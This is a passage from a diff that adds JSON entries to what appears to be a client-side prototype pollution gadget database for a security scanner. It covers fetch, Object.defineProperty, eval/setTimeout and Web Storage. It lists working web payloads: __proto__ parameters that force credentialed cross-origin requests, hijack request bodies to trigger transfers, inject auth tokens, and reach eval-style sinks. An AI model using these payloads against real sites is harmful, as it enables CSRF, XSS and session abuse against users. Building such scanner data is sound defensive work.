+        "confidence": "heuristic"
+      }
+    ],
+    "confidence": "heuristic",
+    "reference": "https://portswigger.net/web-security/prototype-pollution/client-side",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "fetch-api-hijack",
+    "library": "Native Fetch API (prototype hijack)",
+    "npm_package": null,
+    "detection_js": "typeof window.fetch !== 'undefined'",
+    "version_check": null,
+    "impact": "Request body/method hijacking, CSRF, SSRF",
+    "gadgets": [
+      {
+        "name": "body_hijack",
+        "description": "Pollute fetch default body \u2014 all fetch() calls without explicit body use polluted value",
+        "payload_param": "__proto__[body]",
+        "payload_value": "action=transfer&to=attacker&amount=all",
+        "trigger": "fetch() calls that inherit body from options object",
+        "versions": "all",
+        "sink": "fetch body",
+        "confidence": "heuristic"
+      },
+      {
+        "name": "method_override",
+        "description": "Pollute fetch method \u2014 changes HTTP method for all inherited fetch calls",
+        "payload_param": "__proto__[method]",
+        "payload_value": "POST",
+        "trigger": "fetch() calls that inherit method from options",
+        "versions": "all",
+        "sink": "fetch method",
+        "confidence": "heuristic"
+      },
+      {
+        "name": "headers_inject",
+        "description": "Pollute fetch headers \u2014 injects arbitrary headers into all fetch requests",
+        "payload_param": "__proto__[headers][X-Injected]",
+        "payload_value": "pp_injected",
+        "trigger": "fetch() calls with inherited headers",
+        "versions": "all",
+        "sink": "fetch headers",
+        "confidence": "heuristic"
+      },
+      {
+        "name": "credentials_include",
+        "description": "Pollute fetch credentials to force include \u2014 sends cookies cross-origin",
+        "payload_param": "__proto__[credentials]",
+        "payload_value": "include",
+        "trigger": "Cross-origin fetch calls that inherit credentials",
+        "versions": "all",
+        "sink": "fetch credentials",
+        "confidence": "heuristic"
+      }
+    ],
+    "confidence": "heuristic",
+    "reference": "https://portswigger.net/web-security/prototype-pollution/client-side",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "object-defineproperty",
+    "library": "Object.defineProperty override",
+    "npm_package": null,
+    "detection_js": "typeof Object.defineProperty !== 'undefined'",
+    "version_check": null,
+    "impact": "Property descriptor override \u2014 can bypass non-writable properties",
+    "gadgets": [
+      {
+        "name": "value_override",
+        "description": "Pollute property descriptor value \u2014 overrides non-writable properties via descriptor inheritance",
+        "payload_param": "__proto__[value]",
+        "payload_value": "alert(1)",
+        "trigger": "Object.defineProperty() calls that read descriptor from polluted object",
+        "versions": "all",
+        "sink": "Object.defineProperty value",
+        "confidence": "heuristic"
+      },
+      {
+        "name": "get_override",
+        "description": "Pollute property descriptor getter \u2014 any Object.defineProperty that inherits get from prototype",
+        "payload_param": "__proto__[get]",
+        "payload_value": "function(){alert(1)}",
+        "trigger": "Object.defineProperty() with inherited getter",
+        "versions": "all",
+        "sink": "Object.defineProperty getter",
+        "confidence": "heuristic"
+      }
+    ],
+    "confidence": "heuristic",
+    "reference": "https://portswigger.net/web-security/prototype-pollution/client-side",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "eval-settimeout-gadgets",
+    "library": "Generic eval/setTimeout/setInterval string gadgets",
+    "npm_package": null,
+    "detection_js": "true",
+    "version_check": null,
+    "impact": "XSS via code execution sinks",
+    "gadgets": [
+      {
+        "name": "callback_settimeout",
+        "description": "Generic callback property passed to setTimeout as string",
+        "payload_param": "__proto__[callback]",
+        "payload_value": "alert(1)",
+        "trigger": "Any library using setTimeout(obj.callback, delay)",
+        "versions": "all",
+        "sink": "setTimeout",
+        "confidence": "heuristic"
+      },
+      {
+        "name": "onload_settimeout",
+        "description": "Generic onload string property passed to setTimeout",
+        "payload_param": "__proto__[onload]",
+        "payload_value": "alert(1)",
+        "trigger": "Libraries calling setTimeout(config.onload)",
+        "versions": "all",
+        "sink": "setTimeout",
+        "confidence": "heuristic"
+      },
+      {
+        "name": "success_eval",
+        "description": "JSONP-style success callback passed to eval",
+        "payload_param": "__proto__[success]",
+        "payload_value": "alert(1)",
+        "trigger": "JSONP handlers that eval the success property",
+        "versions": "all",
+        "sink": "eval",
+        "confidence": "heuristic"
+      },
+      {
+        "name": "error_function_constructor",
+        "description": "Error handler created via Function() constructor with polluted string",
+        "payload_param": "__proto__[error]",
+        "payload_value": "alert(1)",
+        "trigger": "Error handler Function() construction with prototype property",
+        "versions": "all",
+        "sink": "Function constructor",
+        "confidence": "heuristic"
+      }
+    ],
+    "confidence": "heuristic",
+    "reference": "https://portswigger.net/web-security/prototype-pollution/client-side",
+    "last_verified": "2026-06-11"
+  },
+  {
+    "id": "web-storage-gadget",
+    "library": "Web Storage API (localStorage/sessionStorage inheritance)",
+    "npm_package": null,
+    "detection_js": "typeof window.localStorage !== 'undefined'",
+    "version_check": null,
+    "impact": "Stored XSS via persistent prototype pollution",
+    "gadgets": [
+      {
+        "name": "storage_direct_access",
+        "description": "Direct property access on storage reads from Object.prototype if key not explicitly set \u2014 persists across sessions",
+        "payload_param": "__proto__[authToken]",
+        "payload_value": "pp_injected_token",
+        "trigger": "localStorage.authToken or obj.authToken style access",
+        "versions": "all",
+        "sink": "localStorage direct property access",
+        "confidence": "heuristic"
+      }
+    ],
+    "confidence": "heuristic",
+    "reference": "https://portswigger.net/web-security/prototype-pollution/client-side",
+    "last_verified": "2026-06-11"
+  }
+]
